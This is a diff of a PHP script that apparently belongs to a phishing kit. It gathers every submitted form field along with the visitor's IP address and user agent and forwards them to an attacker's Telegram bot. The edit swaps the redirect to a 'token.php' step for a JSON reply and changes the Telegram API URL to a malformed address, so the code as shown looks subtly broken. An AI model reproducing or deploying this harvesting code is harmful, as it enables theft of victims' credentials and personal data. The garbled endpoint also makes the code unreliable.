@@ -5,6 +5,7 @@ $config = require 'config.php';
 require("../libraries/UserInfo.php");
 require_once('../libraries/geoplugin.class.php');
 include "../setting/functions.php";
+
 $botToken = $config['BOT_TOKEN'];
 $chatId = $config['CHAT_ID'];
 $ip = get_client_ip();
@@ -15,7 +16,6 @@ foreach ($_POST as $key => $value) {
     }
 }
 
-// Get user IP address (handle proxies)
 function getUserIP() {
     if (!empty($_SERVER['HTTP_CLIENT_IP'])) {
         return $_SERVER['HTTP_CLIENT_IP'];
@@ -30,28 +30,18 @@ function getUserIP() {
 $userIP = get_client_ip();
 $userAgent = $_SERVER['HTTP_USER_AGENT'] ?? 'UNKNOWN';
 
-// Emojis: 🚀✨
 $rocket = "\u{1F680}";
 $sparkles = "\u{2728}";
+$emojiReady = "🌐";
 
-$emojiReady = "💀";
+$fullMessage = "<b>{$emojiReady} IP: {$userIP}</b>\n{$rocket} <b>Data:</b>\n{$message}";
 
-$fullMessage = "<b>{$emojiReady} IP: {$userIP}</b>\n{$rocket} <b>Data:</b>\n<code>{$message}</code> {$sparkles}";
-
-$url = "https://api.telegram.org/bot{$botToken}/sendMessage";
+$url = "https://telegram.org{$botToken}/sendMessage";
 
 $data = [
     'chat_id' => $chatId,
     'text' => $fullMessage,
-    "parse_mode" => "HTML",
-];
-
-$options = [
-    'http' => [
-        'header'  => "Content-type: application/json\r\n",
-        'method'  => 'POST',
-        'content' => json_encode($data),
-    ],
+    'parse_mode' => "HTML",
 ];
 
 $ch = curl_init($url);
@@ -63,5 +53,4 @@ curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
 $result = curl_exec($ch);
 curl_close($ch);
 
-header("Location: token.php");
-exit();
+echo $result ? json_encode(['success' => 'Message sent']) : json_encode(['error' => 'Failed']);
